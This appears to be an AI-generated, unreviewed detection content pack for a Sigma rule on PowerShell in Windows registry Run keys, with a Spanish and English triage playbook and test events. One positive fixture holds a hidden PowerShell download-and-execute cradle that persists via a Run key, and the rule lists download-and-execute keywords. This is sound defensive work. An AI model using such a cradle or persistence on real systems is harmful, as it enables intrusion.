@@ -1,0 +1,129 @@
+{
+  "rule": {
+    "id": "8d85cf08-bf97-4260-ba49-986a2a65129c",
+    "title": "Suspicious PowerShell In Registry Run Keys",
+    "level": "medium",
+    "status": "test",
+    "author": "frack113, Florian Roth (Nextron Systems)",
+    "path": "windows/registry/registry_set/registry_set_powershell_in_run_keys.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/registry/registry_set/registry_set_powershell_in_run_keys.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1547.001"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Un proceso escribió un valor en una clave Run, RunOnce o Policies\\Explorer\\Run que contiene PowerShell o código de estilo PowerShell. Ese comando se ejecutará automáticamente en el próximo inicio de sesión o arranque.",
+      "what_it_detects": "Eventos registry_set donde TargetObject está bajo claves Run, RunOnce, RunOnceEx, WOW6432Node Run o Policies\\Explorer\\Run y Details contiene indicadores de PowerShell como powershell, pwsh, -nop, -w hidden, -encodedcommand, -ExecutionPolicy Bypass, FromBase64String, IEX, DownloadString o Invoke-WebRequest.",
+      "why_it_matters": "Las claves Run son una vía común de persistencia (ATT&CK T1547.001, Registry Run Keys / Startup Folder). Un PowerShell oculto, codificado o que descarga y ejecuta código en un valor de autoinicio suele pertenecer a un loader o backdoor. En HKLM se ejecuta para todos los usuarios que inician sesión.",
+      "triage_steps": [
+        "Revise Details completo. Decodifique el contenido de -encodedcommand o FromBase64String y extraiga URLs, IPs y rutas.",
+        "Revise TargetObject: HKLM o Policies\\Explorer\\Run implican privilegios de administrador. HKU\\<SID> indica el usuario afectado.",
+        "Identifique el Image que escribió el valor y su proceso padre. reg.exe, powershell.exe, wscript.exe, mshta.exe u Office son más sospechosos que un instalador.",
+        "Revise la creación de procesos, la red y los archivos del mismo host en +/- 15 minutos. Busque descargas, scripts creados y la primera ejecución del valor.",
+        "Verifique si existen los scripts o archivos referenciados en Details. Obtenga sus hash y consulte su reputación.",
+        "Busque el mismo nombre de valor o Details en otros hosts y revise alertas previas del mismo usuario y host."
+      ],
+      "false_positives": [
+        "Scripts legítimos de administración o de terceros configurados al inicio de sesión, como agentes de inventario, mapeo de unidades o configuración. Establezca una línea base para su entorno.",
+        "Instaladores o herramientas RMM que registran ayudantes de PowerShell en RunOnce para pasos posteriores a la instalación.",
+        "Ejercicios autorizados de red team o pruebas de Atomic Red Team para T1547.001."
+      ],
+      "response_steps": [
+        "Confirme con el responsable del activo o con el registro de cambios si el valor es esperado. Si lo es, ajuste la regla para ese valor exacto.",
+        "Si es malicioso, aísle el endpoint y bloquee las URLs o IPs del comando decodificado.",
+        "Exporte el valor del registro como evidencia y luego elimínelo junto con los payloads y las tareas que referencie.",
+        "Restablezca las credenciales del usuario afectado si se ejecutó código con su cuenta. Busque los mismos indicadores en toda la flota."
+      ],
+      "severity_rationale": "Medium es adecuado porque PowerShell en claves Run es un indicio fuerte de persistencia, pero los scripts legítimos de inicio de sesión también lo usan, así que hay que validar el contexto."
+    },
+    "en": {
+      "summary": "A process wrote a registry Run, RunOnce or Policies\\Explorer\\Run value that holds PowerShell or PowerShell-style code. The command will run automatically at the next logon or boot.",
+      "what_it_detects": "registry_set events where TargetObject is under a Run, RunOnce, RunOnceEx, WOW6432Node Run or Policies\\Explorer\\Run key and Details contains PowerShell markers such as powershell, pwsh, -nop, -w hidden, -encodedcommand, -ExecutionPolicy Bypass, FromBase64String, IEX, DownloadString or Invoke-WebRequest.",
+      "why_it_matters": "Run keys are a common way to persist (ATT&CK T1547.001, Registry Run Keys / Startup Folder). Hidden, encoded or download-and-execute PowerShell in an autostart value often belongs to a loader or backdoor. In HKLM it runs for every user who logs on.",
+      "triage_steps": [
+        "Read Details in full. Decode any -encodedcommand or FromBase64String content and extract URLs, IPs and file paths.",
+        "Check TargetObject: HKLM or Policies\\Explorer\\Run means admin rights were used. HKU\\<SID> shows which user is affected.",
+        "Identify the writing Image and its parent process. Writes by reg.exe, powershell.exe, wscript.exe, mshta.exe or Office apps are more suspicious than writes by an installer.",
+        "Review process creation, network and file events on the same host within +/- 15 minutes. Look for downloads, script drops and the first execution of the value.",
+        "Check whether scripts or files referenced in Details exist. Get their hashes and look them up.",
+        "Look for the same value name or Details on other hosts, and check earlier alerts for this user and host."
+      ],
+      "false_positives": [
+        "Legitimate admin or third-party scripts set to run at logon, such as inventory, mapping or config agents. Baseline them for your environment.",
+        "Software installers or RMM tools that register PowerShell helpers in RunOnce for post-install steps.",
+        "Authorized red team exercises or Atomic Red Team tests for T1547.001."
+      ],
+      "response_steps": [
+        "Confirm with the asset owner or change records whether the value is expected. If it is, tune the rule for that exact value.",
+        "If it is malicious, isolate the endpoint and block any URLs or IPs found in the decoded command.",
+        "Export the registry value as evidence, then delete it along with any payloads and scheduled tasks it references.",
+        "Reset the affected user's credentials if code ran under that user. Hunt across the fleet for the same indicators."
+      ],
+      "severity_rationale": "Medium fits because PowerShell in Run keys is a strong persistence signal, but legitimate logon scripts also use it, so someone has to check the context."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "Hidden PowerShell download cradle written to the HKCU Run key by reg.exe",
+        "event": {
+          "EventID": 13,
+          "EventType": "SetValue",
+          "Computer": "WS-0142.andes.example.com",
+          "User": "ANDES\\jperez",
+          "Image": "C:\\Windows\\System32\\reg.exe",
+          "TargetObject": "HKU\\S-1-5-21-1111111111-2222222222-3333333333-1104\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\WinUpdater",
+          "Details": "powershell.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('https://updates.example.com/a.ps1')\""
+        }
+      },
+      {
+        "description": "pwsh with ExecutionPolicy Bypass written to the HKLM Policies Explorer Run key",
+        "event": {
+          "EventID": 13,
+          "EventType": "SetValue",
+          "Computer": "SRV-FILE-02.andes.example.com",
+          "User": "ANDES\\adm-mrojas",
+          "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "TargetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\\SvcHelper",
+          "Details": "C:\\Program Files\\PowerShell\\7\\pwsh -ExecutionPolicy Bypass -File C:\\Users\\Public\\svc.ps1"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Legitimate OneDrive autostart in the Run key with no PowerShell indicators",
+        "event": {
+          "EventID": 13,
+          "EventType": "SetValue",
+          "Computer": "WS-0142.andes.example.com",
+          "User": "ANDES\\jperez",
+          "Image": "C:\\Program Files\\Microsoft OneDrive\\OneDrive.exe",
+          "TargetObject": "HKU\\S-1-5-21-1111111111-2222222222-3333333333-1104\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDrive",
+          "Details": "\"C:\\Program Files\\Microsoft OneDrive\\OneDrive.exe\" /background"
+        }
+      },
+      {
+        "description": "PowerShell typed into the Run dialog is recorded in Explorer\\RunMRU, which is not an autostart key",
+        "event": {
+          "EventID": 13,
+          "EventType": "SetValue",
+          "Computer": "WS-0142.andes.example.com",
+          "User": "ANDES\\jperez",
+          "Image": "C:\\Windows\\explorer.exe",
+          "TargetObject": "HKU\\S-1-5-21-1111111111-2222222222-3333333333-1104\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a",
+          "Details": "powershell -nop\\1"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
